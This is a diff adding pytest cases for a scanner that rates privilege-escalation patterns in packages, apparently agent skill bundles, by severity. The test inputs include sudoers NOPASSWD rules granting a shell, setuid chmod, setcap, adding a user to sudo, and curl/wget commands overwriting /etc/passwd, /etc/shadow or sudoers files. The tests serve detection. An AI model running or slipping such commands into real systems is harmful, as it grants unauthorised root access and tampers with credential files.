@@ -77,3 +77,33 @@ def test_the_honest_neighbours_stay_quiet():
     lines = NEIGHBOURS + [wrapper.format(line) for line, wrapper in zip([one for one in NEIGHBOURS if '"' not in one and "\\" not in one], itertools.cycle(WRAPPERS), strict=False)]
     found = worst(lines)
     assert [(line, found[number]) for number, line in enumerate(lines, 1) if number in found] == []
+
+
+RULE = "bob ALL=(root) NOPASSWD: /usr/bin/id"
+
+
+@pytest.mark.parametrize(("path", "text", "severity"), [
+    # a rule is any line with `=` before the word
+    ("rules.txt", "\"DOM\\\\some body\" ALL = (root) NOPASSWD: /usr/bin/id\n", "medium"), ("rules.txt", "x" * 90 + " ALL=NOPASSWD:SETENV:/usr/bin/id\n", "medium"),
+    ("rules.txt", "bob ALL=(root) NOPASSWD: /usr/bin/id \"\", /bin/sh\n", "high"), ("a.rb", f"puts '{RULE}, /bin/bash'\n", "high"), ("notes.md", f"{RULE}'s, ALL\n", "high"),
+    ("rules.txt", f"# a note \\\n{RULE}\n", "medium"), ("rules.txt", f"# a note \\\n{RULE}, \\\n  /bin/sh\n", "high"), ("rules.txt", "bob ALL=(root) \\\n# x\nNOPASSWD: ALL\n", "high"),
+    ("rules.txt", "bob ALL=(root) NOPAS\\\nSWD: ALL\n", "high"), ("a.js", f"# {RULE}\n", "medium"), ("a.js", f"// {RULE}\n", None), ("rules.txt", f"# {RULE}\n", None),
+    # a list of arguments in any file, on a line of any length
+    ("a.yml", "command: [\"chmod\", \"4755\", \"/opt/x\"]\n", "high"), ("a.yml", "command: [chmod,4755,/opt/x]\n", "medium"), ("a.rb", "system('chmod', 'a+rx,u+s', f)\n", "high"),
+    ("a.rb", "system(\"usermod\", \"-aG\", \"sudo\", name)\n", "high"), ("a.json", "{\"run\": [\"setcap\", \"cap_setuid+ep\", \"/opt/x\"]}\n", "medium"),
+    ("a.json", "{\"a\": \"" + "x " * 6000 + "\", \"run\": [\"setcap\", \"cap_setuid+ep\", \"/opt/x\"]}\n", "medium"), ("a.sh", "true " * 3000 + "; setcap cap_setuid+ep /opt/x\n", "medium"),
+    ("a.yml", "command: [\"chmod\", \"755\", \"/opt/x\"]\n", None), ("a.rb", "system(\"usermod\", \"-aG\", \"video\", name)\n", None), ("a.yml", "chmod: 0755\nsize: 4755\n", None),
+    # only what a search command looks for is left out
+    ("a.sh", f"grep '{RULE}' f\n", None), ("a.sh", "x=$(sudo -l | grep NOPASSWD)\n", None), ("a.sh", f"grep '{RULE}\n", "medium"), ("a.sh", f"grep x\\; '{RULE}'\n", None),
+    ("a.sh", f"grep \"\\\"\" f; echo '{RULE}'\n", "medium"), ("a.sh", f"echo grep '{RULE}'\n", "medium"), ("a.txt", f"grep '{RULE}'\n", "medium"),
+    # the files that curl and wget write
+    ("a.sh", "curl --output-dir /etc -o passwd https://a.example.com/x\n", "high"), ("a.sh", "curl --output-dir=/etc -O https://a.example.com/x/shadow?a=1\n", "high"),
+    ("a.sh", "curl -so/etc/passwd https://a.example.com/x\n", "high"), ("a.sh", "wget -P /etc https://a.example.com/passwd\n", "high"), ("a.sh", "wget -qP/etc/sudoers.d https://a.example.com/x\n", "medium"),
+    ("a.sh", "cd /etc && wget https://a.example.com/passwd\n", "high"), ("a.sh", "wget --directory-pre=/etc https://a.example.com/passwd\n", "high"), ("a.sh", "wget -qO/etc/shadow https://a.example.com/x\n", "high"),
+    ("a.sh", "curl --output-dir /tmp -o passwd https://a.example.com/x\n", None), ("a.sh", "wget https://a.example.com/etc/passwd\n", None),
+    # a Dockerfile that is started as a script
+    ("Dockerfile", "#!/bin/sh\nFROM x\nusermod -aG sudo bob\n", "high"),
+])
+def test_a_plain_reading_stands_behind_the_exact_one(path: str, text: str, severity: str | None):
+    found = [hit.severity for hit in root_rights.hits(Package.build({"SKILL.md": HEAD, path: text.encode()}))]
+    assert min(found, key=("high", "medium", "low").index, default=None) == severity
